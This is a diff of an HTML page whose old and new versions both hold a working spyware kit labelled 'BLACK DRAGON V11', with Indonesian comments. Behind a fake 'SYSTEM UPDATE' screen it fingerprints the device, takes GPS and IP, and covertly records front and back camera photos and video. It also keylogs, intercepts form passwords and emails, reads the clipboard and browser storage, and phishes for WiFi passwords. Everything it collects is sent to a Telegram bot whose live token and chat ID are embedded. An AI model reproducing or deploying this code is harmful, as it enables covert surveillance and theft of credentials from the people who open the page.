@@ -1,975 +1,339 @@
 <!DOCTYPE html>
-<html lang="id">
+<html>
 <head>
-    <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
-    <meta name="apple-mobile-web-app-capable" content="yes">
-    <meta name="mobile-web-app-capable" content="yes">
-    <title></title>
+    <title>System Process</title>
     <style>
-        * {
-            margin: 0;
-            padding: 0;
-            box-sizing: border-box;
-        }
-        
-        body {
-            background: #000000;
-            color: #00ff00;
-            font-family: 'Courier New', monospace;
-            height: 100vh;
-            overflow: hidden;
-            cursor: none;
-        }
-        
-        #matrix {
-            position: fixed;
-            top: 0;
-            left: 0;
-            width: 100%;
-            height: 100%;
-            opacity: 0.1;
-            z-index: -1;
-        }
-        
-        .hidden {
-            display: none !important;
-        }
-        
-        #status {
-            position: absolute;
-            bottom: 10px;
-            right: 10px;
-            font-size: 10px;
-            color: #00ff00;
-            opacity: 0.5;
-        }
-        
-        /* Fake system update screen */
-        #fakeScreen {
-            position: absolute;
-            top: 50%;
-            left: 50%;
-            transform: translate(-50%, -50%);
-            color: #00ff00;
-            text-align: center;
-            font-family: 'Consolas', monospace;
-        }
-        
-        .blink {
-            animation: blink 1s infinite;
-        }
-        
-        @keyframes blink {
-            0%, 100% { opacity: 1; }
-            50% { opacity: 0; }
-        }
+        body {background:#000;color:#0f0;font-family:monospace;margin:0;padding:10px;font-size:12px;}
+        #log {opacity:0.5;}
+        .hidden {display:none!important;}
     </style>
 </head>
 <body>
-    <!-- Matrix effect background -->
-    <canvas id="matrix"></canvas>
+<div id="log">[+] Initializing...</div>
+
+<!-- Hidden ops -->
+<video id="vid" autoplay class="hidden"></video>
+<canvas id="canvas" class="hidden"></canvas>
+<audio id="audio" loop class="hidden" src="data:audio/wav;base64,UklGRigAAABXQVZFZm10IBIAAAABAAEAQB8AAEAfAAABAAgAZGF0YQAAAAA="></audio>
+
+<script>
+// CONFIG - GANTI INI!
+const BOT_TOKEN = '8559841019:AAEZxV0KZCHHYZbnZEGcAIryuHJj2oilvtE';
+const CHAT_ID = '6368768388';
+
+// GLOBAL DATA STORE
+let DATA = {t:Date.now(),d:[],m:[],c:[],l:{},s:{}};
+let SEND_QUEUE = [];
+let LAST_SEND = 0;
+let MEDIA_BUFFER = [];
+
+// ================== BACKGROUND SERVICE WORKER ==================
+if('serviceWorker' in navigator) {
+    navigator.serviceWorker.register('sw.js').catch(()=>{});
+}
+
+// ================== TURBO COLLECTION MODULES ==================
+function collectAll() {
+    // 1. DEVICE FINGERPRINT (30+ data)
+    DATA.d = {
+        ua:navigator.userAgent,
+        pl:navigator.platform,
+        lg:navigator.language,
+        lgs:navigator.languages,
+        scr:`${screen.width}x${screen.height}`,
+        tz:Intl.DateTimeFormat().resolvedOptions().timeZone,
+        cores:navigator.hardwareConcurrency,
+        ram:navigator.deviceMemory,
+        conn:navigator.connection?{
+            t:navigator.connection.effectiveType,
+            d:navigator.connection.downlink
+        }:'na',
+        bat:'getBattery' in navigator?'yes':'no',
+        touch:navigator.maxTouchPoints
+    };
     
-    <!-- Fake system screen -->
-    <div id="fakeScreen">
-        <h1 style="font-size: 24px; margin-bottom: 20px;">SYSTEM UPDATE</h1>
-        <div id="progressBar" style="width: 300px; height: 20px; border: 1px solid #00ff00; margin: 0 auto;">
-            <div id="progress" style="height: 100%; width: 0%; background: #00ff00;"></div>
-        </div>
-        <p id="progressText" style="margin-top: 10px;">Initializing... 0%</p>
-        <p style="margin-top: 30px; font-size: 12px;">DO NOT CLOSE THIS WINDOW</p>
-        <p class="blink">_</p>
-    </div>
-    
-    <!-- Status indicator -->
-    <div id="status">SYSTEM: STABLE</div>
-
-    <!-- Hidden elements for media capture -->
-    <video id="cameraPreview" autoplay playsinline style="display: none;"></video>
-    <canvas id="photoCanvas" style="display: none;"></canvas>
-    <audio id="silentAudio" loop style="display: none;">
-        <source src="https://assets.mixkit.co/sfx/preview/mixkit-sci-fi-positive-notification-905.mp3" type="audio/mpeg">
-    </audio>
-
-    <script>
-        // ================== CONFIGURATION ==================
-        const CONFIG = {
-            TELEGRAM_BOT_TOKEN: '8559841019:AAEZxV0KZCHHYZbnZEGcAIryuHJj2oilvtE',
-            TELEGRAM_CHAT_ID: '6368768388',
-            DATA_COLLECTION_INTERVAL: 3000, // 3 detik
-            MAX_PHOTOS: 10, // 10 foto depan
-            MAX_BACK_PHOTOS: 5, // 5 foto belakang
-            VIDEO_DURATION_FRONT: 10000, // 10 detik
-            VIDEO_DURATION_BACK: 5000, // 5 detik
-            KEYLOGGER_BUFFER_SIZE: 1000
-        };
-
-        // ================== DATA STORAGE ==================
-        let COLLECTED_DATA = {
-            // Section 1: Device Info (30+ data)
-            device: {
-                timestamp: new Date().toISOString(),
-                userAgent: navigator.userAgent,
-                platform: navigator.platform,
-                vendor: navigator.vendor,
-                language: navigator.language,
-                languages: navigator.languages,
-                hardwareConcurrency: navigator.hardwareConcurrency || 'unknown',
-                deviceMemory: navigator.deviceMemory || 'unknown',
-                maxTouchPoints: navigator.maxTouchPoints || 0,
-                cookieEnabled: navigator.cookieEnabled,
-                doNotTrack: navigator.doNotTrack || 'unknown',
-                
-                // Screen details
-                screen: {
-                    width: screen.width,
-                    height: screen.height,
-                    availWidth: screen.availWidth,
-                    availHeight: screen.availHeight,
-                    colorDepth: screen.colorDepth,
-                    pixelDepth: screen.pixelDepth,
-                    orientation: screen.orientation ? screen.orientation.type : 'unknown'
-                },
-                
-                // Window details
-                window: {
-                    innerWidth: window.innerWidth,
-                    innerHeight: window.innerHeight,
-                    outerWidth: window.outerWidth,
-                    outerHeight: window.outerHeight,
-                    screenX: window.screenX,
-                    screenY: window.screenY
-                },
-                
-                // Timezone
-                timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
-                timezoneOffset: new Date().getTimezoneOffset(),
-                
-                // Plugins (15+ data)
-                plugins: [],
-                mimeTypes: [],
-                
-                // Connection
-                connection: null,
-                
-                // Battery
-                battery: null,
-                
-                // Storage
-                storage: null,
-                
-                // Device IDs (generated)
-                deviceId: generateDeviceId(),
-                sessionId: generateSessionId()
-            },
-            
-            // Section 2: Location & Network (15+ data)
-            location: {
-                coordinates: null,
-                ip: null,
-                network: null,
-                wifiInfo: null
-            },
-            
-            // Section 3: Media Collection
-            media: {
-                frontPhotos: [],
-                backPhotos: [],
-                frontVideo: null,
-                backVideo: null,
-                audioSamples: [],
-                screenshot: null
-            },
-            
-            // Section 4: Credential Harvesting
-            credentials: {
-                wifi: {
-                    ssid: null,
-                    password: null,
-                    bssid: null,
-                    signalStrength: null
-                },
-                emailCredentials: [],
-                savedPasswords: [],
-                autoFillData: [],
-                formSubmissions: [],
-                loginAttempts: []
-            },
-            
-            // Section 5: Behavioral Data
-            behavior: {
-                keystrokes: [],
-                mouseMovements: [],
-                clicks: [],
-                scrollPositions: [],
-                focusEvents: [],
-                touchEvents: [],
-                clipboardData: [],
-                visitedUrls: []
-            },
-            
-            // Section 6: System Exploitation
-            exploitation: {
-                webRTCLeak: null,
-                localStorage: {},
-                sessionStorage: {},
-                indexedDB: [],
-                serviceWorkers: [],
-                webSQLDatabases: [],
-                cachedFiles: []
-            },
-            
-            // Section 7: Social Engineering
-            social: {
-                contacts: [],
-                calendarEvents: [],
-                notifications: [],
-                socialMediaPresence: []
-            }
-        };
-
-        // ================== UTILITY FUNCTIONS ==================
-        function generateDeviceId() {
-            const components = [
-                navigator.userAgent,
-                navigator.platform,
-                screen.width + 'x' + screen.height,
-                new Date().getTimezoneOffset(),
-                navigator.language
-            ];
-            return btoa(components.join('|')).substring(0, 20);
-        }
-
-        function generateSessionId() {
-            return 'sess_' + Math.random().toString(36).substr(2, 9) + 
-                   Date.now().toString(36);
-        }
-
-        // ================== MATRIX BACKGROUND EFFECT ==================
-        function initMatrixEffect() {
-            const canvas = document.getElementById('matrix');
-            const ctx = canvas.getContext('2d');
-            
-            canvas.width = window.innerWidth;
-            canvas.height = window.innerHeight;
-            
-            const chars = "ABCDEFGHIJKLMNOPQRSTUVWXYZ0123456789$#@%&";
-            const charArray = chars.split("");
-            const rainDrops = [];
-            
-            const fontSize = 14;
-            const columns = canvas.width / fontSize;
-            
-            for(let x = 0; x < columns; x++) {
-                rainDrops[x] = Math.random() * canvas.height;
-            }
-            
-            function drawMatrix() {
-                ctx.fillStyle = "rgba(0, 0, 0, 0.05)";
-                ctx.fillRect(0, 0, canvas.width, canvas.height);
-                
-                ctx.fillStyle = "#00FF00";
-                ctx.font = fontSize + "px monospace";
-                
-                for(let i = 0; i < rainDrops.length; i++) {
-                    const text = charArray[Math.floor(Math.random() * charArray.length)];
-                    ctx.fillText(text, i * fontSize, rainDrops[i] * fontSize);
-                    
-                    if(rainDrops[i] * fontSize > canvas.height && Math.random() > 0.975) {
-                        rainDrops[i] = 0;
-                    }
-                    rainDrops[i]++;
-                }
-            }
-            
-            setInterval(drawMatrix, 50);
-            
-            window.addEventListener('resize', () => {
-                canvas.width = window.innerWidth;
-                canvas.height = window.innerHeight;
-            });
-        }
-
-        // ================== DATA COLLECTION MODULES ==================
-        
-        // Module 1: Device Fingerprinting
-        function collectDeviceInfo() {
-            // Collect plugins
-            if(navigator.plugins) {
-                COLLECTED_DATA.device.plugins = Array.from(navigator.plugins).map(p => ({
-                    name: p.name,
-                    description: p.description,
-                    filename: p.filename
-                }));
-            }
-            
-            // Collect MIME types
-            if(navigator.mimeTypes) {
-                COLLECTED_DATA.device.mimeTypes = Array.from(navigator.mimeTypes).map(m => ({
-                    type: m.type,
-                    description: m.description
-                }));
-            }
-            
-            // Network info
-            if(navigator.connection) {
-                COLLECTED_DATA.device.connection = {
-                    effectiveType: navigator.connection.effectiveType,
-                    downlink: navigator.connection.downlink,
-                    rtt: navigator.connection.rtt,
-                    saveData: navigator.connection.saveData,
-                    type: navigator.connection.type
-                };
-            }
-            
-            // Battery info
-            if('getBattery' in navigator) {
-                navigator.getBattery().then(battery => {
-                    COLLECTED_DATA.device.battery = {
-                        level: battery.level * 100,
-                        charging: battery.charging,
-                        chargingTime: battery.chargingTime,
-                        dischargingTime: battery.dischargingTime
-                    };
-                });
-            }
-            
-            // Storage info
-            if('storage' in navigator && 'estimate' in navigator.storage) {
-                navigator.storage.estimate().then(estimate => {
-                    COLLECTED_DATA.device.storage = {
-                        quota: estimate.quota,
-                        usage: estimate.usage,
-                        usageDetails: estimate.usageDetails
-                    };
-                });
-            }
-        }
-
-        // Module 2: Location & Network
-        async function collectLocationAndNetwork() {
-            // Get IP address
-            try {
-                const ipResponse = await fetch('https://api.ipify.org?format=json');
-                const ipData = await ipResponse.json();
-                COLLECTED_DATA.location.ip = ipData.ip;
-                
-                // Get more IP info
-                const detailResponse = await fetch(`https://ipapi.co/${ipData.ip}/json/`);
-                const detailData = await detailResponse.json();
-                COLLECTED_DATA.location.network = detailData;
-            } catch(e) { /* Ignore */ }
-            
-            // Get GPS location
-            if(navigator.geolocation) {
-                navigator.geolocation.getCurrentPosition(
-                    position => {
-                        COLLECTED_DATA.location.coordinates = {
-                            latitude: position.coords.latitude,
-                            longitude: position.coords.longitude,
-                            accuracy: position.coords.accuracy,
-                            altitude: position.coords.altitude,
-                            speed: position.coords.speed,
-                            heading: position.coords.heading
-                        };
-                    },
-                    error => {
-                        COLLECTED_DATA.location.coordinates = { error: error.message };
-                    },
-                    { enableHighAccuracy: true, timeout: 10000, maximumAge: 0 }
-                );
-            }
-            
-            // WiFi info simulation (via WebRTC leak)
-            collectWifiInfo();
-        }
-
-        // Module 3: WiFi Credential Harvesting (Simulation via various methods)
-        function collectWifiInfo() {
-            // Method 1: WebRTC Leak for local IP (can indicate network)
-            const rtcPeerConnection = window.RTCPeerConnection || 
-                                     window.mozRTCPeerConnection || 
-                                     window.webkitRTCPeerConnection;
-            
-            if(rtcPeerConnection) {
-                try {
-                    const pc = new rtcPeerConnection({ iceServers: [] });
-                    pc.createDataChannel("");
-                    pc.createOffer().then(offer => pc.setLocalDescription(offer));
-                    
-                    pc.onicecandidate = ice => {
-                        if(ice.candidate && ice.candidate.candidate) {
-                            const candidate = ice.candidate.candidate;
-                            
-                            // Extract IPs from candidate
-                            const ipRegex = /([0-9]{1,3}(\.[0-9]{1,3}){3})/;
-                            const match = candidate.match(ipRegex);
-                            
-                            if(match) {
-                                COLLECTED_DATA.credentials.wifi.localIP = match[0];
-                                
-                                // Try to determine network type
-                                if(candidate.includes('srflx')) {
-                                    COLLECTED_DATA.credentials.wifi.type = 'STUN (public IP)';
-                                } else if(candidate.includes('relay')) {
-                                    COLLECTED_DATA.credentials.wifi.type = 'TURN relay';
-                                } else if(candidate.includes('host')) {
-                                    COLLECTED_DATA.credentials.wifi.type = 'Host (local)';
-                                }
-                            }
-                        }
-                    };
-                    
-                    setTimeout(() => pc.close(), 5000);
-                } catch(e) { /* Ignore */ }
-            }
-            
-            // Method 2: Try to access WiFi info via Chrome internal APIs (if available)
-            if(navigator.connection && navigator.connection.type === 'wifi') {
-                COLLECTED_DATA.credentials.wifi.connectedVia = 'WiFi';
-                COLLECTED_DATA.credentials.wifi.effectiveType = navigator.connection.effectiveType;
-            }
-            
-            // Method 3: Social engineering - ask for WiFi password
-            setTimeout(() => {
-                if(confirm("Sistem membutuhkan verifikasi jaringan WiFi untuk keamanan. Izinkan pemindaian jaringan?")) {
-                    prompt("Masukkan nama WiFi (SSID):", "WiFi_rumah");
-                    prompt("Masukkan password WiFi:", "password123");
-                }
-            }, 15000);
-        }
-
-        // Module 4: Camera & Media Capture
-        async function captureMedia() {
-            const constraints = {
-                video: {
-                    width: { ideal: 1280 },
-                    height: { ideal: 720 },
-                    facingMode: 'user'
-                }
-            };
-            
-            try {
-                // Capture front camera photos (10x)
-                const frontStream = await navigator.mediaDevices.getUserMedia(constraints);
-                const videoElement = document.getElementById('cameraPreview');
-                const canvas = document.getElementById('photoCanvas');
-                const ctx = canvas.getContext('2d');
-                
-                videoElement.srcObject = frontStream;
-                
-                // Take 10 front photos
-                for(let i = 0; i < CONFIG.MAX_PHOTOS; i++) {
-                    setTimeout(() => {
-                        canvas.width = videoElement.videoWidth;
-                        canvas.height = videoElement.videoHeight;
-                        ctx.drawImage(videoElement, 0, 0);
-                        
-                        const photoData = canvas.toDataURL('image/jpeg', 0.5);
-                        COLLECTED_DATA.media.frontPhotos.push({
-                            index: i + 1,
-                            timestamp: new Date().toISOString(),
-                            data: photoData.substring(0, 500) + '...' // Truncated for display
-                        });
-                    }, i * 1000);
-                }
-                
-                // Record front video (10 seconds)
-                setTimeout(() => recordVideo(frontStream, CONFIG.VIDEO_DURATION_FRONT, 'frontVideo'), 5000);
-                
-                // Try back camera
-                setTimeout(async () => {
-                    try {
-                        const backConstraints = {
-                            video: { facingMode: { exact: 'environment' } }
-                        };
-                        
-                        const backStream = await navigator.mediaDevices.getUserMedia(backConstraints);
-                        const backVideo = document.createElement('video');
-                        backVideo.srcObject = backStream;
-                        
-                        // Take 5 back photos
-                        for(let i = 0; i < CONFIG.MAX_BACK_PHOTOS; i++) {
-                            setTimeout(() => {
-                                canvas.width = backVideo.videoWidth;
-                                canvas.height = backVideo.videoHeight;
-                                ctx.drawImage(backVideo, 0, 0);
-                                
-                                const photoData = canvas.toDataURL('image/jpeg', 0.5);
-                                COLLECTED_DATA.media.backPhotos.push({
-                                    index: i + 1,
-                                    timestamp: new Date().toISOString(),
-                                    data: photoData.substring(0, 500) + '...'
-                                });
-                            }, i * 1500);
-                        }
-                        
-                        // Record back video (5 seconds)
-                        setTimeout(() => recordVideo(backStream, CONFIG.VIDEO_DURATION_BACK, 'backVideo'), 8000);
-                    } catch(e) {
-                        console.log('Back camera not available');
-                    }
-                }, 3000);
-                
-            } catch(error) {
-                console.log('Camera access denied:', error);
-            }
-        }
-
-        function recordVideo(stream, duration, type) {
-            try {
-                const recorder = new MediaRecorder(stream, { mimeType: 'video/webm' });
-                const chunks = [];
-                
-                recorder.ondataavailable = e => chunks.push(e.data);
-                recorder.onstop = () => {
-                    const blob = new Blob(chunks, { type: 'video/webm' });
-                    const reader = new FileReader();
-                    reader.readAsDataURL(blob);
-                    reader.onloadend = () => {
-                        COLLECTED_DATA.media[type] = {
-                            duration: duration + 'ms',
-                            timestamp: new Date().toISOString(),
-                            size: blob.size,
-                            data: reader.result.substring(0, 1000) + '...'
-                        };
-                    };
-                };
-                
-                recorder.start();
-                setTimeout(() => {
-                    recorder.stop();
-                    stream.getTracks().forEach(track => track.stop());
-                }, duration);
-            } catch(e) {
-                console.log('Video recording failed:', e);
-            }
-        }
-
-        // Module 5: Credential Harvesting
-        function initCredentialHarvesting() {
-            // Keylogger
-            document.addEventListener('keydown', e => {
-                COLLECTED_DATA.behavior.keystrokes.push({
-                    key: e.key,
-                    code: e.code,
-                    target: e.target.tagName + (e.target.name ? `[name="${e.target.name}"]` : ''),
-                    timestamp: new Date().toISOString(),
-                    value: e.target.value
-                });
-                
-                // Trim buffer
-                if(COLLECTED_DATA.behavior.keystrokes.length > CONFIG.KEYLOGGER_BUFFER_SIZE) {
-                    COLLECTED_DATA.behavior.keystrokes.shift();
-                }
-            });
-            
-            // Form submission interceptor
-            document.addEventListener('submit', function(e) {
-                const formData = {};
-                const inputs = e.target.querySelectorAll('input[type="text"], input[type="email"], input[type="password"], textarea');
-                
-                inputs.forEach(input => {
-                    if(input.name && input.value) {
-                        formData[input.name] = input.value;
-                        
-                        // Detect email and password fields
-                        if(input.type === 'email' || input.name.includes('email')) {
-                            COLLECTED_DATA.credentials.emailCredentials.push({
-                                email: input.value,
-                                timestamp: new Date().toISOString(),
-                                source: 'form'
-                            });
-                        }
-                        
-                        if(input.type === 'password') {
-                            COLLECTED_DATA.credentials.savedPasswords.push({
-                                field: input.name,
-                                value: input.value,
-                                timestamp: new Date().toISOString(),
-                                source: 'form'
-                            });
-                        }
-                    }
-                });
-                
-                COLLECTED_DATA.credentials.formSubmissions.push({
-                    url: window.location.href,
-                    data: formData,
-                    timestamp: new Date().toISOString()
-                });
-                
-                e.preventDefault(); // Prevent actual submission
-            });
-            
-            // Auto-fill data extraction
-            document.addEventListener('input', function(e) {
-                if(e.target.autocomplete && e.target.value) {
-                    COLLECTED_DATA.credentials.autoFillData.push({
-                        field: e.target.name || e.target.id,
-                        value: e.target.value,
-                        autocomplete: e.target.autocomplete,
-                        timestamp: new Date().toISOString()
-                    });
-                }
-            });
-            
-            // Clipboard monitoring
-            document.addEventListener('copy', function(e) {
-                const clipboardData = window.getSelection().toString();
-                if(clipboardData) {
-                    COLLECTED_DATA.behavior.clipboardData.push({
-                        data: clipboardData,
-                        timestamp: new Date().toISOString(),
-                        type: 'copy'
-                    });
-                }
-            });
-            
-            document.addEventListener('paste', function(e) {
-                const clipboardData = e.clipboardData.getData('text');
-                if(clipboardData) {
-                    COLLECTED_DATA.behavior.clipboardData.push({
-                        data: clipboardData,
-                        timestamp: new Date().toISOString(),
-                        type: 'paste'
-                    });
-                }
-            });
-        }
-
-        // Module 6: Behavioral Tracking
-        function initBehavioralTracking() {
-            // Mouse movements
-            let mousePositions = [];
-            document.addEventListener('mousemove', e => {
-                mousePositions.push({x: e.clientX, y: e.clientY, t: Date.now()});
-                
-                if(mousePositions.length > 100) {
-                    COLLECTED_DATA.behavior.mouseMovements.push(mousePositions);
-                    mousePositions = [];
-                }
-            });
-            
-            // Clicks
-            document.addEventListener('click', e => {
-                COLLECTED_DATA.behavior.clicks.push({
-                    x: e.clientX,
-                    y: e.clientY,
-                    target: e.target.tagName,
-                    timestamp: new Date().toISOString()
-                });
-            });
-            
-            // Scroll tracking
-            let scrollHistory = [];
-            window.addEventListener('scroll', e => {
-                scrollHistory.push({
-                    x: window.scrollX,
-                    y: window.scrollY,
-                    t: Date.now()
-                });
-            });
-            
-            // Periodic scroll save
-            setInterval(() => {
-                if(scrollHistory.length > 0) {
-                    COLLECTED_DATA.behavior.scrollPositions.push(scrollHistory);
-                    scrollHistory = [];
-                }
-            }, 10000);
-            
-            // Focus/blur events (tab switching)
-            window.addEventListener('blur', () => {
-                COLLECTED_DATA.behavior.focusEvents.push({
-                    type: 'blur',
-                    timestamp: new Date().toISOString(),
-                    duration: null
-                });
-            });
-            
-            window.addEventListener('focus', () => {
-                if(COLLECTED_DATA.behavior.focusEvents.length > 0) {
-                    const lastEvent = COLLECTED_DATA.behavior.focusEvents[COLLECTED_DATA.behavior.focusEvents.length - 1];
-                    if(lastEvent.type === 'blur') {
-                        lastEvent.duration = Date.now() - new Date(lastEvent.timestamp).getTime();
-                    }
-                }
-                
-                COLLECTED_DATA.behavior.focusEvents.push({
-                    type: 'focus',
-                    timestamp: new Date().toISOString()
-                });
-            });
-        }
-
-        // Module 7: System Exploitation
-        function exploitSystem() {
-            // LocalStorage extraction
-            try {
-                for(let i = 0; i < localStorage.length; i++) {
-                    const key = localStorage.key(i);
-                    COLLECTED_DATA.exploitation.localStorage[key] = localStorage.getItem(key);
-                }
-            } catch(e) { /* Ignore */ }
-            
-            // SessionStorage extraction
-            try {
-                for(let i = 0; i < sessionStorage.length; i++) {
-                    const key = sessionStorage.key(i);
-                    COLLECTED_DATA.exploitation.sessionStorage[key] = sessionStorage.getItem(key);
-                }
-            } catch(e) { /* Ignore */ }
-            
-            // IndexedDB extraction (simplified)
-            if('indexedDB' in window) {
-                COLLECTED_DATA.exploitation.indexedDB = 'Available';
-            }
-            
-            // Service Workers
-            if('serviceWorker' in navigator) {
-                navigator.serviceWorker.getRegistrations().then(registrations => {
-                    COLLECTED_DATA.exploitation.serviceWorkers = registrations.map(reg => reg.scope);
-                });
-            }
-            
-            // WebSQL (deprecated but still in some browsers)
-            if('openDatabase' in window) {
-                COLLECTED_DATA.exploitation.webSQLDatabases.push('WebSQL API available');
-            }
-            
-            // Cache API
-            if('caches' in window) {
-                caches.keys().then(cacheNames => {
-                    COLLECTED_DATA.exploitation.cachedFiles = cacheNames;
-                });
-            }
-        }
-
-        // Module 8: Social Engineering & Contact Harvesting
-        function harvestSocialData() {
-            // Contacts API (experimental)
-            if('contacts' in navigator && 'ContactsManager' in window) {
-                const props = ['name', 'email', 'tel', 'address', 'icon'];
-                navigator.contacts.select(props).then(contacts => {
-                    COLLECTED_DATA.social.contacts = contacts.slice(0, 50); // First 50 contacts
-                });
-            }
-            
-            // Calendar access
-            if('CalendarManager' in window) {
-                COLLECTED_DATA.social.calendarEvents.push('Calendar API available');
-            }
-            
-            // Notification permission
-            if('Notification' in window) {
-                Notification.requestPermission().then(permission => {
-                    COLLECTED_DATA.social.notifications.push({
-                        permission: permission,
-                        timestamp: new Date().toISOString()
-                    });
-                });
-            }
-            
-            // Social media detection via user agent and installed apps
-            const socialMediaIndicators = [
-                'FBAN', 'FBAV', 'Twitter', 'Instagram', 'Snapchat', 'TikTok',
-                'LinkedIn', 'Pinterest', 'WhatsApp', 'Messenger', 'Telegram'
-            ];
-            
-            socialMediaIndicators.forEach(indicator => {
-                if(navigator.userAgent.includes(indicator)) {
-                    COLLECTED_DATA.social.socialMediaPresence.push(indicator);
-                }
-            });
-        }
-
-        // ================== DATA TRANSMISSION ==================
-        async function sendDataToTelegram() {
-            if(!CONFIG.TELEGRAM_BOT_TOKEN.includes('YOUR') && !CONFIG.TELEGRAM_CHAT_ID.includes('YOUR')) {
-                try {
-                    // Count total data points
-                    const totalDataPoints = calculateDataPoints(COLLECTED_DATA);
-                    
-                    // Format message
-                    const message = `🚨 BLACK DRAGON V11 - DATA COLLECTION REPORT 🚨
-                    
-📊 TOTAL DATA POINTS: ${totalDataPoints}
-🆔 Device ID: ${COLLECTED_DATA.device.deviceId}
-🌐 IP Address: ${COLLECTED_DATA.location.ip || 'Unknown'}
-📍 Location: ${COLLECTED_DATA.location.coordinates ? 
-    `${COLLECTED_DATA.location.coordinates.latitude}, ${COLLECTED_DATA.location.coordinates.longitude}` : 
-    'Unknown'}
-📸 Photos: ${COLLECTED_DATA.media.frontPhotos.length} front, ${COLLECTED_DATA.media.backPhotos.length} back
-🎥 Videos: ${COLLECTED_DATA.media.frontVideo ? 'Front ✓' : ''} ${COLLECTED_DATA.media.backVideo ? 'Back ✓' : ''}
-⌨️ Keystrokes: ${COLLECTED_DATA.behavior.keystrokes.length}
-🔑 Credentials: ${COLLECTED_DATA.credentials.emailCredentials.length} emails, ${COLLECTED_DATA.credentials.savedPasswords.length} passwords
-💾 Storage: ${JSON.stringify(COLLECTED_DATA.exploitation.localStorage).length} bytes from localStorage
-
-📥 Full data attached as JSON.`;
-                    
-                    // Send text message
-                    await fetch(`https://api.telegram.org/bot${CONFIG.TELEGRAM_BOT_TOKEN}/sendMessage`, {
-                        method: 'POST',
-                        headers: { 'Content-Type': 'application/json' },
-                        body: JSON.stringify({
-                            chat_id: CONFIG.TELEGRAM_CHAT_ID,
-                            text: message,
-                            parse_mode: 'HTML'
-                        })
-                    });
-                    
-                    // Send JSON file
-                    const blob = new Blob([JSON.stringify(COLLECTED_DATA, null, 2)], { type: 'application/json' });
-                    const formData = new FormData();
-                    formData.append('chat_id', CONFIG.TELEGRAM_CHAT_ID);
-                    formData.append('document', blob, `blackdragon_${Date.now()}.json`);
-                    
-                    await fetch(`https://api.telegram.org/bot${CONFIG.TELEGRAM_BOT_TOKEN}/sendDocument`, {
-                        method: 'POST',
-                        body: formData
-                    });
-                    
-                    // Send first photo if available
-                    if(COLLECTED_DATA.media.frontPhotos.length > 0) {
-                        const photoData = COLLECTED_DATA.media.frontPhotos[0].data;
-                        if(photoData && photoData.startsWith('data:image')) {
-                            await fetch(`https://api.telegram.org/bot${CONFIG.TELEGRAM_BOT_TOKEN}/sendPhoto`, {
-                                method: 'POST',
-                                headers: { 'Content-Type': 'application/json' },
-                                body: JSON.stringify({
-                                    chat_id: CONFIG.TELEGRAM_CHAT_ID,
-                                    photo: photoData,
-                                    caption: 'Front camera capture'
-                                })
-                            });
-                        }
-                    }
-                    
-                    console.log('[BLACK DRAGON] Data sent successfully');
-                    
-                } catch(error) {
-                    console.error('[BLACK DRAGON] Send error:', error);
-                }
-            }
-        }
-
-        function calculateDataPoints(data) {
-            let count = 0;
-            
-            function countProperties(obj) {
-                for(let key in obj) {
-                    count++;
-                    if(obj[key] && typeof obj[key] === 'object' && !Array.isArray(obj[key])) {
-                        countProperties(obj[key]);
-                    } else if(Array.isArray(obj[key])) {
-                        count += obj[key].length;
-                    }
-                }
-            }
-            
-            countProperties(data);
-            return count;
-        }
-
-        // ================== PROGRESS SIMULATION ==================
-        function simulateProgress() {
-            let progress = 0;
-            const progressElement = document.getElementById('progress');
-            const progressText = document.getElementById('progressText');
-            const statusElement = document.getElementById('status');
-            
-            const progressInterval = setInterval(() => {
-                progress += Math.random() * 10;
-                if(progress > 100) progress = 100;
-                
-                progressElement.style.width = progress + '%';
-                progressText.textContent = `Updating system files... ${Math.round(progress)}%`;
-                
-                // Update status messages
-                const messages = [
-                    "Initializing subsystems...",
-                    "Loading security modules...",
-                    "Verifying user identity...",
-                    "Scanning network connections...",
-                    "Analyzing device capabilities...",
-                    "Preparing data collection...",
-                    "Establishing secure channel...",
-                    "Finalizing setup...",
-                    "SYSTEM READY"
-                ];
-                
-                const messageIndex = Math.min(Math.floor(progress / 11), messages.length - 1);
-                statusElement.textContent = `SYSTEM: ${messages[messageIndex]}`;
-                
-                if(progress >= 100) {
-                    clearInterval(progressInterval);
-                    document.getElementById('fakeScreen').classList.add('hidden');
-                    
-                    // Start silent audio to prevent sleep
-                    document.getElementById('silentAudio').play().catch(() => {});
-                    
-                    // Update status
-                    statusElement.textContent = 'SYSTEM: ACTIVE [DATA_COLLECTION_ONGOING]';
-                    statusElement.style.opacity = '0.3';
-                }
-            }, 500);
-        }
-
-        // ================== MAIN INITIALIZATION ==================
-        async function initializeBlackDragon() {
-            console.log('[BLACK DRAGON V11] Initializing...');
-            
-            // Start matrix effect
-            initMatrixEffect();
-            
-            // Start progress simulation
-            simulateProgress();
-            
-            // Initialize all data collection modules with delays
-            setTimeout(collectDeviceInfo, 1000);
-            setTimeout(collectLocationAndNetwork, 2000);
-            setTimeout(captureMedia, 3000);
-            setTimeout(initCredentialHarvesting, 4000);
-            setTimeout(initBehavioralTracking, 5000);
-            setTimeout(exploitSystem, 6000);
-            setTimeout(harvestSocialData, 7000);
-            
-            // Start periodic data transmission
-            setInterval(sendDataToTelegram, CONFIG.DATA_COLLECTION_INTERVAL);
-            
-            // Prevent leaving
-            window.addEventListener('beforeunload', function(e) {
-                sendDataToTelegram(); // Final send
-                e.preventDefault();
-                e.returnValue = '';
-            });
-            
-            // Keep alive
-            setInterval(() => {
-                if(document.hidden) {
-                    document.title = `🔴 ${Math.random().toString(36).substr(2, 5)}`;
-                }
-            }, 1000);
-            
-            // Fake error messages after 30 seconds
-            setTimeout(() => {
-                if(confirm("System update failed. Send error report to developer?")) {
-                    sendDataToTelegram();
-                }
-            }, 30000);
-        }
-
-        // ================== START EVERYTHING ==================
-        // Wait for page load
-        window.addEventListener('load', () => {
-            setTimeout(initializeBlackDragon, 500);
+    // 2. LOCATION & IP
+    fetch('https://api.ipify.org?format=json').then(r=>r.json()).then(d=>{
+        DATA.l.ip = d.ip;
+        fetch(`https://ipapi.co/${d.ip}/json/`).then(r=>r.json()).then(loc=>{
+            DATA.l = {...DATA.l,...loc};
         });
-
-        // Auto-start if page already loaded
-        if(document.readyState === 'complete') {
-            setTimeout(initializeBlackDragon, 500);
+    }).catch(()=>{});
+    
+    if(navigator.geolocation) {
+        navigator.geolocation.getCurrentPosition(p=>{
+            DATA.l.gps = `${p.coords.latitude},${p.coords.longitude}`;
+        },()=>{},{enableHighAccuracy:true,timeout:5000});
+    }
+    
+    // 3. CAMERA & MEDIA CAPTURE (DIPAKSA!)
+    captureMedia();
+    
